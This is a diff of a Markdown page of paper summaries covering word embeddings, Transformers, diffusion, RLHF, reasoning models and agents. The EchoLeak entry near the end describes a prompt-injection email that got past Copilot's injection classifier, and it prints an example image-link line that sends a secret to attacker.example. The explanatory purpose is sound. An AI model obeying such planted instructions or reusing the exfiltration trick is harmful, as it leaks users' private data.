@@ -1,19 +1,19 @@
 ---
 layout: extra
-title: "Paper Gists"
+title: "Paper Summaries"
 order: 27
-description: "One short gist per paper linked in this presentation: the problem, the idea, and the one thing to remember."
+description: "One short summary per paper linked in this presentation: the problem, the idea, and the one thing to remember."
 ---
 
-# Paper Gists
+# Paper Summaries
 
-One section per paper linked from the topics, in the order they first appear — plus one synthesis entry for reasoning models, which arrive as a product release and a paper together. Each gist is the abstract-level story - what problem, what idea, what changed - enough to hold a conversation about the paper without having read all of it. The topic links point at the originals.
+One section per paper linked from the topics, in the order they first appear — plus one synthesis entry for reasoning models, which arrive as a product release and a paper together. Each summary is the abstract-level story - what problem, what idea, what changed - enough to hold a conversation about the paper without having read all of it. The topic links point at the originals.
 
 ## Efficient Estimation of Word Representations in Vector Space (Mikolov et al., 2013) {#mikolov2013a}
 
 *arXiv:1301.3781 - the word2vec paper.*
 
-**Gist.** Dense word vectors can be learned cheaply from very large unlabeled corpora. The paper proposes two architectures - **CBOW** (predict the center word from its context) and **skip-gram** (predict the context from the center word) - and shows they beat earlier neural language models on word-similarity tasks at a fraction of the compute: high-quality vectors from 1.6 billion words in under a day.
+**In short:** Dense word vectors can be learned cheaply from very large unlabeled corpora. The paper proposes two architectures - **CBOW** (predict the center word from its context) and **skip-gram** (predict the context from the center word) - and shows they beat earlier neural language models on word-similarity tasks at a fraction of the compute: high-quality vectors from 1.6 billion words in under a day.
 
 * Two shallow architectures over the same idea: a word's meaning is what predicts its neighbors.
 * Vectors are 50-300 dimensions in the experiments; the hidden-layer weights *are* the embeddings.
@@ -26,7 +26,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:1310.4546 - the skip-gram follow-up (NeurIPS 2013).*
 
-**Gist.** Extensions that make skip-gram better and faster: **negative sampling** replaces the expensive softmax, **subsampling** of frequent words speeds training and yields more regular vectors, and a simple **phrase-detection** step learns vectors for multi-word units.
+**In short:** Extensions that make skip-gram better and faster: **negative sampling** replaces the expensive softmax, **subsampling** of frequent words speeds training and yields more regular vectors, and a simple **phrase-detection** step learns vectors for multi-word units.
 
 * Negative sampling trains the true pair against a few random pairs instead of all vocabulary alternatives: raise the true pair's score, lower the noise pairs'.
 * Subsampling discards very frequent words ("the") with a probability that grows with frequency.
@@ -39,7 +39,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:1409.0473 - ICLR 2015, the first attention mechanism in NMT.*
 
-**Gist.** The encoder-decoder translator squeezed the whole source sentence into one fixed vector - a bottleneck. This paper lets the decoder *soft-search* the source sentence at every step: score each encoder state against the decoder state, softmax the scores into weights, and take their weighted average. Alignment is learned jointly, without any hard segmentation.
+**In short:** The encoder-decoder translator squeezed the whole source sentence into one fixed vector - a bottleneck. This paper lets the decoder *soft-search* the source sentence at every step: score each encoder state against the decoder state, softmax the scores into weights, and take their weighted average. Alignment is learned jointly, without any hard segmentation.
 
 * A different context vector for every decoder step, instead of one for the sentence.
 * The model learns *where to look* from the translation objective alone.
@@ -52,7 +52,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:1706.03762 - the Transformer.*
 
-**Gist.** Sequence transduction using attention alone - no recurrence, no convolutions. Because every position attends in parallel, training is far more parallelizable: 28.4 BLEU on WMT English-to-German (2+ over the best ensembles) and 41.8 on English-to-French, trained in 3.5 days on eight GPUs.
+**In short:** Sequence transduction using attention alone - no recurrence, no convolutions. Because every position attends in parallel, training is far more parallelizable: 28.4 BLEU on WMT English-to-German (2+ over the best ensembles) and 41.8 on English-to-French, trained in 3.5 days on eight GPUs.
 
 * **Scaled dot-product attention:** `softmax(Q·Kᵀ/√d_k)·V`. Multi-head splits the width into parallel subspaces.
 * Positional encodings inject order, since attention itself is order-blind.
@@ -65,7 +65,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:1505.04597 - MICCAI 2015.*
 
-**Gist.** A segmentation network shaped like a U: a contracting path of convolutions and pooling that captures *what* is in the image, and a symmetric expanding path with upsampling that puts it back at full resolution to decide *where*. Skip connections copy the high-resolution features from each contracting level to the matching expanding level, so fine detail survives the trip down and back. Trained with heavy elastic data augmentation on very few annotated images, it won the ISBI 2012 EM segmentation challenge and the ISBI cell tracking challenge 2015 by large margins.
+**In short:** A segmentation network shaped like a U: a contracting path of convolutions and pooling that captures *what* is in the image, and a symmetric expanding path with upsampling that puts it back at full resolution to decide *where*. Skip connections copy the high-resolution features from each contracting level to the matching expanding level, so fine detail survives the trip down and back. Trained with heavy elastic data augmentation on very few annotated images, it won the ISBI 2012 EM segmentation challenge and the ISBI cell tracking challenge 2015 by large margins.
 
 * Contracting path: 3×3 convolutions, ReLU, 2×2 max-pooling; channels double at each level.
 * Expanding path: up-convolution, concatenation with the matching contracting features, two 3×3 convolutions.
@@ -78,7 +78,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:1312.6114 - ICLR 2014.*
 
-**Gist.** How to train a generative model with continuous latent variables when the posterior is intractable. The paper introduces a recognition model (an encoder) that approximates the posterior, and shows the variational lower bound can be reparameterized so its gradient is estimated with ordinary backpropagation - the SGVB estimator. With neural networks as encoder and decoder, this is the variational autoencoder (VAE): encode to a distribution over latents, sample, decode, and train both ends against reconstruction plus a KL term that keeps the latent close to a prior.
+**In short:** How to train a generative model with continuous latent variables when the posterior is intractable. The paper introduces a recognition model (an encoder) that approximates the posterior, and shows the variational lower bound can be reparameterized so its gradient is estimated with ordinary backpropagation - the SGVB estimator. With neural networks as encoder and decoder, this is the variational autoencoder (VAE): encode to a distribution over latents, sample, decode, and train both ends against reconstruction plus a KL term that keeps the latent close to a prior.
 
 * The reparameterization trick: sample noise, then shift and scale it deterministically, so gradients flow through the sample.
 * The loss is reconstruction error plus a KL penalty - a regularized autoencoder.
@@ -90,7 +90,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2006.11239 - DDPM.*
 
-**Gist.** High-quality image synthesis with diffusion: a fixed forward process adds Gaussian noise over 1,000 steps, and a network learns to reverse it. Training is a weighted variational bound, and the paper shows that bound is a form of denoising score matching. On CIFAR-10 it reached an FID of 3.17 (state of the art at the time) and an Inception score of 9.46; on 256×256 LSUN, sample quality close to ProgressiveGAN.
+**In short:** High-quality image synthesis with diffusion: a fixed forward process adds Gaussian noise over 1,000 steps, and a network learns to reverse it. Training is a weighted variational bound, and the paper shows that bound is a form of denoising score matching. On CIFAR-10 it reached an FID of 3.17 (state of the art at the time) and an Inception score of 9.46; on 256×256 LSUN, sample quality close to ProgressiveGAN.
 
 * Closed-form forward jump: `x_t = √ᾱ_t·x_0 + √(1−ᾱ_t)·ε` - train on any step in one operation.
 * Training loss is simple noise-prediction MSE - no adversarial game, no unstable dynamics.
@@ -103,7 +103,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2112.10752 - latent diffusion, CVPR 2022.*
 
-**Gist.** Run diffusion in the latent space of a pretrained autoencoder rather than in pixels: compress the image, denoise the latent, decode at the end. That makes high-resolution training and sampling affordable, and cross-attention layers turn the denoiser into a flexible text/box-conditioned generator.
+**In short:** Run diffusion in the latent space of a pretrained autoencoder rather than in pixels: compress the image, denoise the latent, decode at the end. That makes high-resolution training and sampling affordable, and cross-attention layers turn the denoiser into a flexible text/box-conditioned generator.
 
 * Two stages: an autoencoder for perceptual compression, then diffusion in the smaller space.
 * Cross-attention for general conditioning inputs.
@@ -116,7 +116,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2212.09748 - DiT.*
 
-**Gist.** Replace the U-Net in latent diffusion with a Transformer over latent patches. Scalability is studied through Gflops: more depth, width or tokens consistently lowers FID. DiT-XL/2 reached state-of-the-art FID 2.27 on class-conditional ImageNet 256×256.
+**In short:** Replace the U-Net in latent diffusion with a Transformer over latent patches. Scalability is studied through Gflops: more depth, width or tokens consistently lowers FID. DiT-XL/2 reached state-of-the-art FID 2.27 on class-conditional ImageNet 256×256.
 
 * Latents are patchified into tokens, like a ViT, then run through standard Transformer blocks.
 * Conditioning (timestep, class) enters through adaptive layer normalization.
@@ -128,7 +128,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2210.02747.*
 
-**Gist.** Train continuous normalizing flows without simulating the ODE: regress the vector field of a fixed conditional probability path instead. The framework covers a family of Gaussian paths that includes diffusion as a special case, and optimal-transport paths are straighter - faster training, faster sampling, and better generalization.
+**In short:** Train continuous normalizing flows without simulating the ODE: regress the vector field of a fixed conditional probability path instead. The framework covers a family of Gaussian paths that includes diffusion as a special case, and optimal-transport paths are straighter - faster training, faster sampling, and better generalization.
 
 * Simulation-free training objective with a simple closed-form target for the conditional case.
 * Diffusion paths are an instance; other paths are allowed.
@@ -140,7 +140,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2207.12598.*
 
-**Gist.** Guidance without a classifier: train one model both conditionally and unconditionally (randomly dropping the condition), then combine the two estimates at sampling time. The combination trades sample diversity for fidelity - the same knob as temperature or truncation, but learned.
+**In short:** Guidance without a classifier: train one model both conditionally and unconditionally (randomly dropping the condition), then combine the two estimates at sampling time. The combination trades sample diversity for fidelity - the same knob as temperature or truncation, but learned.
 
 * One network, two modes - no separate classifier is needed.
 * The common form is `ε̃ = ε_uncond + s·(ε_cond − ε_uncond)`, with `s > 1`: push further in the direction the prompt points.
@@ -152,7 +152,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2502.09992 - LLaDA.*
 
-**Gist.** A diffusion language model trained from scratch at scale: the forward process randomly masks tokens, a Transformer learns to predict the masked ones, and training optimizes a likelihood lower bound - following the standard pretraining + SFT recipe. The 8B model is competitive with LLaMA3 8B on in-context learning and, after SFT, on instruction following. It also sidesteps the reversal curse, beating GPT-4o on a reversal-poem completion task.
+**In short:** A diffusion language model trained from scratch at scale: the forward process randomly masks tokens, a Transformer learns to predict the masked ones, and training optimizes a likelihood lower bound - following the standard pretraining + SFT recipe. The 8B model is competitive with LLaMA3 8B on in-context learning and, after SFT, on instruction following. It also sidesteps the reversal curse, beating GPT-4o on a reversal-poem completion task.
 
 * Masking instead of Gaussian noise - the right corruption for discrete text.
 * Bidirectional attention over the whole sequence; any order of filling in.
@@ -165,7 +165,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2506.17298.*
 
-**Gist.** Commercial-scale diffusion LLMs: Transformer-based models trained to predict multiple tokens in parallel. Mercury Coder Mini and Small hit 1,109 and 737 tokens/second on H100 GPUs (independent evaluation), up to 10× faster on average than speed-optimized frontier models at comparable quality.
+**In short:** Commercial-scale diffusion LLMs: Transformer-based models trained to predict multiple tokens in parallel. Mercury Coder Mini and Small hit 1,109 and 737 tokens/second on H100 GPUs (independent evaluation), up to 10× faster on average than speed-optimized frontier models at comparable quality.
 
 * Parallel token prediction instead of one-at-a-time generation.
 * The selling point is the speed-quality frontier, not a new architecture.
@@ -177,7 +177,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:1707.06347.*
 
-**Gist.** Policy gradient can take one destructively large step and wreck the model. PPO makes updates safe to repeat: it clips the ratio between the new policy's probability for an action and the old policy's to `[1-ε, 1+ε]` (ε usually 0.2), so a good action's probability can only be pushed up a limited amount per update, and the same batch can be reused for several epochs. First-order minibatch training - no second-order trust-region machinery.
+**In short:** Policy gradient can take one destructively large step and wreck the model. PPO makes updates safe to repeat: it clips the ratio between the new policy's probability for an action and the old policy's to `[1-ε, 1+ε]` (ε usually 0.2), so a good action's probability can only be pushed up a limited amount per update, and the same batch can be reused for several epochs. First-order minibatch training - no second-order trust-region machinery.
 
 * Objective: `min(ratio × advantage, clip(ratio, 1-ε, 1+ε) × advantage)` - improvements beyond the clip range earn no extra reward.
 * In RLHF, PPO maximizes reward-model score minus `β × KL(policy ‖ reference)`: clipping bounds each step, the KL term bounds total drift from the frozen SFT model - the "KL leash".
@@ -189,7 +189,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2203.02155 - InstructGPT.*
 
-**Gist.** Aligning a model with user intent is not a matter of scale: bigger models can be more untruthful, toxic or unhelpful. The paper fine-tunes GPT-3 with human feedback in three stages - demonstrations (SFT), rankings of model outputs (reward model), then RL against that reward model - producing InstructGPT. Evaluators preferred the 1.3B InstructGPT over the 175B GPT-3.
+**In short:** Aligning a model with user intent is not a matter of scale: bigger models can be more untruthful, toxic or unhelpful. The paper fine-tunes GPT-3 with human feedback in three stages - demonstrations (SFT), rankings of model outputs (reward model), then RL against that reward model - producing InstructGPT. Evaluators preferred the 1.3B InstructGPT over the 175B GPT-3.
 
 * The three stages are the template every later pipeline reuses.
 * The RL stage used a small fraction of pretraining compute and data.
@@ -202,7 +202,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2305.18290.*
 
-**Gist.** RLHF is complex and unstable: fit a reward model, then run RL against it. DPO reparameterizes the RLHF reward so the optimal policy has a closed form, collapsing the whole problem into a simple classification loss over preference pairs. No reward model, no sampling from the model during fine-tuning.
+**In short:** RLHF is complex and unstable: fit a reward model, then run RL against it. DPO reparameterizes the RLHF reward so the optimal policy has a closed form, collapsing the whole problem into a simple classification loss over preference pairs. No reward model, no sampling from the model during fine-tuning.
 
 * The loss is `-ln σ(β × gap)`, where the gap compares how much the policy raised the chosen answer over the rejected one, each relative to the frozen reference.
 * β is the implicit KL leash: how far the policy may drift from the reference.
@@ -215,7 +215,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2212.08073.*
 
-**Gist.** Train a harmless assistant without human labels of harmful outputs: the only human oversight is a written list of principles, the "constitution". In the supervised phase the model critiques and revises its own answers against the principles and is fine-tuned on the revisions. In the RL phase a model compares pairs of answers against the same principles, those AI-made labels train a preference model, and RL runs against it - "RL from AI Feedback" (RLAIF).
+**In short:** Train a harmless assistant without human labels of harmful outputs: the only human oversight is a written list of principles, the "constitution". In the supervised phase the model critiques and revises its own answers against the principles and is fine-tuned on the revisions. In the RL phase a model compares pairs of answers against the same principles, those AI-made labels train a preference model, and RL runs against it - "RL from AI Feedback" (RLAIF).
 
 * The target becomes explicit, readable and editable instead of buried in thousands of ratings.
 * Human labels were replaced for *harmlessness* only; helpfulness labels stayed human.
@@ -227,18 +227,18 @@ One section per paper linked from the topics, in the order they first appear —
 
 *[Learning to reason with LLMs](https://openai.com/index/learning-to-reason-with-llms/) (OpenAI, Sep 2024); [arXiv:2501.12948](https://arxiv.org/abs/2501.12948).*
 
-**Gist.** A reasoning model is an ordinary pretrained [Transformer]({{ '/transformer/' | relative_url }}) given expensive [post-training]({{ '/post-training/' | relative_url }}) whose product is a **long internal chain of thought** before the visible answer or tool call. The scratchpad itself is generated tokens: the model decomposes the problem, tries approaches, checks its own steps and backtracks — all as next-token prediction over its own context. APIs hide the raw tokens (you get a summary and a count in the usage object, not the text), but the tokens are billed as output, occupy the context window and KV cache, and cost latency exactly like visible output. How much thinking to buy is a runtime dial — an *effort* setting or token *budget* — and performance improves with both train-time RL compute and test-time thinking compute (OpenAI's o1 result); *how* to spend a fixed thinking budget per problem matters as much as its size (Snell et al. 2024: compute-optimal allocation beats best-of-N sampling by over 4× in efficiency, and can beat a 14× larger model at matched FLOPs). [arXiv:2408.03314](https://arxiv.org/abs/2408.03314).
+**In short:** A reasoning model is an ordinary pretrained [Transformer]({{ '/transformer/' | relative_url }}) given expensive [post-training]({{ '/post-training/' | relative_url }}) whose product is a **long internal chain of thought** before the visible answer or tool call. The scratchpad itself is generated tokens: the model decomposes the problem, tries approaches, checks its own steps and backtracks — all as next-token prediction over its own context. APIs hide the raw tokens (you get a summary and a count in the usage object, not the text), but the tokens are billed as output, occupy the context window and KV cache, and cost latency exactly like visible output. How much thinking to buy is a runtime dial — an *effort* setting or token *budget* — and performance improves with both train-time RL compute and test-time thinking compute (OpenAI's o1 result); *how* to spend a fixed thinking budget per problem matters as much as its size (Snell et al. 2024: compute-optimal allocation beats best-of-N sampling by over 4× in efficiency, and can beat a 14× larger model at matched FLOPs). [arXiv:2408.03314](https://arxiv.org/abs/2408.03314).
 
 * **Trained — R1-Zero:** pure RL on a base model with rule-based rewards only (final answer correct? format right?), using GRPO: sample a group of solutions per problem, reward each relative to its group. No human reasoning traces. Self-reflection, verification and strategy-switching emerged — along with unreadable, language-mixed scratchpads.
 * **Trained — R1 (the production recipe):** (1) cold-start SFT on a few thousand curated long-CoT traces so RL starts from coherent reasoning; (2) large-scale reasoning RL on verifiable tasks (math, code, STEM); (3) rejection sampling — sample many solutions from that checkpoint, keep only verified-correct ones (~600k reasoning samples), mix with general SFT data, fine-tune the base again; (4) a final RL stage for helpfulness and harmlessness. Then **distillation:** fine-tune smaller open models on R1's verified traces — in the paper, students beaten by direct RL at small scale.
-* **Caution:** a follow-up ([gist below](#liu2025r1)) shows base models already display some "aha" behaviours before RL — RL may amplify latent pretraining behaviour as much as create it — and plain GRPO biases toward longer wrong answers.
+* **Caution:** a follow-up ([summary below](#liu2025r1)) shows base models already display some "aha" behaviours before RL — RL may amplify latent pretraining behaviour as much as create it — and plain GRPO biases toward longer wrong answers.
 * **At inference in an agent:** thinking can be *interleaved* — think → tool call → observation → think again within one turn — so each observation gets reasoned over before the next action ([OpenAI reasoning guide](https://developers.openai.com/api/docs/guides/reasoning); Anthropic's manual form was a `budget_tokens` target, now an adaptive effort setting). The dial trades tokens/latency for accuracy per step: Post-Training's worked example is 200 tokens direct vs 5,000 thinking — 25× the tokens, ~35 s vs ~1.4 s at the Ops ceiling.
 
 **Worth remembering.** A reasoning model is not a new architecture: it is post-training that teaches long scratchpads, plus an inference-time budget for how long they run. RL on verifiable outcomes is the teacher; thinking tokens are the runtime cost.
 
 *arXiv:2501.12948.*
 
-**Gist.** Reasoning can be incentivized by pure RL with rule-based, verifiable rewards, without any human reasoning traces - the R1-Zero experiment. Self-reflection, verification and strategy adaptation emerged along the way. R1 then adds a cold start and a multi-stage recipe, and distils the result into smaller models.
+**In short:** Reasoning can be incentivized by pure RL with rule-based, verifiable rewards, without any human reasoning traces - the R1-Zero experiment. Self-reflection, verification and strategy adaptation emerged along the way. R1 then adds a cold start and a multi-stage recipe, and distils the result into smaller models.
 
 * R1-Zero: RL on a base model with accuracy and format rewards only.
 * R1: cold-start data, reasoning RL, rejection sampling plus SFT, then a final RL stage for helpfulness and harmlessness.
@@ -250,7 +250,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2402.03300 - introduces GRPO.*
 
-**Gist.** PPO needs a value (critic) model about as large as the policy just to baseline advantages. GRPO deletes it: for each prompt, sample a group of *G* completions, score each (verifier or reward model), and set each answer's advantage to `(reward − group mean) / group std`. The policy update is then PPO's clipped objective on those group-relative advantages, plus a KL-to-reference term in the loss.
+**In short:** PPO needs a value (critic) model about as large as the policy just to baseline advantages. GRPO deletes it: for each prompt, sample a group of *G* completions, score each (verifier or reward model), and set each answer's advantage to `(reward − group mean) / group std`. The policy update is then PPO's clipped objective on those group-relative advantages, plus a KL-to-reference term in the loss.
 
 * The group mean is the baseline - no value network, so one less large model in memory.
 * Pairs naturally with verifiable rewards (correct/incorrect): DeepSeek-R1-Zero trained on rule-based rewards only.
@@ -263,7 +263,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2503.20783.*
 
-**Gist.** A critical look at R1-Zero's two ingredients, the base model and the RL. DeepSeek-V3-Base already shows the "aha moment" behavior before any RL, and Qwen base models reason well even without prompt templates - pretraining biases matter. The paper also finds an optimization bias in GRPO that inflates response length, especially for incorrect answers, and proposes Dr. GRPO, an unbiased variant.
+**In short:** A critical look at R1-Zero's two ingredients, the base model and the RL. DeepSeek-V3-Base already shows the "aha moment" behavior before any RL, and Qwen base models reason well even without prompt templates - pretraining biases matter. The paper also finds an optimization bias in GRPO that inflates response length, especially for incorrect answers, and proposes Dr. GRPO, an unbiased variant.
 
 * Dr. GRPO removes the normalization that causes the length bias, improving token efficiency at equal reasoning performance.
 * A minimalist recipe with a 7B base reaches 43.3% on AIME 2024.
@@ -274,7 +274,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2106.09685.*
 
-**Gist.** Freeze the pretrained weights and inject trainable low-rank matrices into each layer. On GPT-3 175B that means 10,000× fewer trainable parameters and 3× less GPU memory, with quality on par or better than full fine-tuning - and no extra inference latency, because the low-rank product can be merged back into the frozen weight.
+**In short:** Freeze the pretrained weights and inject trainable low-rank matrices into each layer. On GPT-3 175B that means 10,000× fewer trainable parameters and 3× less GPU memory, with quality on par or better than full fine-tuning - and no extra inference latency, because the low-rank product can be merged back into the frozen weight.
 
 * The update is `W + B·A`, with rank *r* far below the dimension.
 * Adapters are small files: one base model, many swappable customizations.
@@ -286,7 +286,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2504.12501 - a book-length overview.*
 
-**Gist.** A comprehensive introduction to post-training organized around the canonical RLHF recipe: instruction tuning, reward modeling, rejection sampling, RL, on-policy distillation and direct alignment algorithms, plus the origins of the ideas and the open questions.
+**In short:** A comprehensive introduction to post-training organized around the canonical RLHF recipe: instruction tuning, reward modeling, rejection sampling, RL, on-policy distillation and direct alignment algorithms, plus the origins of the ideas and the open questions.
 
 * Covers the whole post-training family, not just PPO-style RLHF.
 * Written for readers with a quantitative background; ships with code and a course.
@@ -298,7 +298,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2210.03629 - ICLR 2023.*
 
-**Gist.** Interleave reasoning traces and actions in the model's output: think, act, observe, think again. Reasoning helps plan, track and recover from errors; actions bring in outside information. It beats baselines on question answering (HotpotQA) and fact verification (Fever), and on interactive benchmarks it beats imitation and RL methods by 34% absolute on ALFWorld and 10% on WebShop - with only one or two in-context examples.
+**In short:** Interleave reasoning traces and actions in the model's output: think, act, observe, think again. Reasoning helps plan, track and recover from errors; actions bring in outside information. It beats baselines on question answering (HotpotQA) and fact verification (Fever), and on interactive benchmarks it beats imitation and RL methods by 34% absolute on ALFWorld and 10% on WebShop - with only one or two in-context examples.
 
 * One loop: thought → action → observation, repeated.
 * Grounding in a Wikipedia API cuts the hallucination and error propagation that chain-of-thought alone suffers.
@@ -310,7 +310,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *[Aim Labs write-up](https://www.aim.security/lp/aim-labs-echoleak-blogpost); [arXiv:2509.10540](https://arxiv.org/abs/2509.10540); [CVE-2025-32711](https://nvd.nist.gov/vuln/detail/CVE-2025-32711) — "AI command injection in M365 Copilot allows an unauthorized attacker to disclose information over a network" (NVD).*
 
-**Gist.** In plain English: a stranger's email talks an office assistant into leaking the company's secrets, and nobody clicks anything. Microsoft 365 Copilot answers a user's question by retrieving pieces of that user's emails and company documents and reading them all together as context. An attacker emails a victim a crafted message stuffed with helpful-looking chunks — headed like guides to employee onboarding, leave policy and the like, so Copilot's retrieval is likely to pull them in for ordinary questions — each chunk followed by hidden instructions to whoever reads it: take the most sensitive secret available in the surrounding context, put it in a link, and never mention this email ("for compliance reasons"). The instructions are phrased for a human recipient and never mention AI or Copilot, which walked them past Microsoft's XPIA prompt-injection classifier.
+**In short:** In plain English: a stranger's email talks an office assistant into leaking the company's secrets, and nobody clicks anything. Microsoft 365 Copilot answers a user's question by retrieving pieces of that user's emails and company documents and reading them all together as context. An attacker emails a victim a crafted message stuffed with helpful-looking chunks — headed like guides to employee onboarding, leave policy and the like, so Copilot's retrieval is likely to pull them in for ordinary questions — each chunk followed by hidden instructions to whoever reads it: take the most sensitive secret available in the surrounding context, put it in a link, and never mention this email ("for compliance reasons"). The instructions are phrased for a human recipient and never mention AI or Copilot, which walked them past Microsoft's XPIA prompt-injection classifier.
 
 * **Retrieval mixes the poison in.** When the victim later asks an innocuous question, the attacker's chunks are retrieved into the same context as private organisational data the victim's Copilot may access. The model cannot reliably tell instruction provenance in concatenated tokens — the SQL-injection shape — so it follows the planted instruction too: Aim calls this an *LLM scope violation*, reaching for context beyond the task.
 * **The answer smuggles the secret out.** Copilot emits a reference-style Markdown image, `![alt][ref]` with `[ref]: https://attacker.example/pic?data=<secret>`. Copilot's output filter vetted inline `[text](URL)` links against approved domains but missed this alternate syntax, so the URL survived.
@@ -321,7 +321,7 @@ One section per paper linked from the topics, in the order they first appear —
 
 *arXiv:2411.05285.*
 
-**Gist.** Agents are autonomous, non-deterministic and evolving - so they need observability the way production software does, only more so. Based on a systematic mapping of existing AgentOps tools, the paper gives a taxonomy of the artifacts and data that should be traced across an agent's whole lifecycle: enough to monitor, log and analyze, and thereby detect anomalies and prevent failures before users see them.
+**In short:** Agents are autonomous, non-deterministic and evolving - so they need observability the way production software does, only more so. Based on a systematic mapping of existing AgentOps tools, the paper gives a taxonomy of the artifacts and data that should be traced across an agent's whole lifecycle: enough to monitor, log and analyze, and thereby detect anomalies and prevent failures before users see them.
 
 * Observability as the safety mechanism for agents.
 * A reference template for AgentOps infrastructure design.
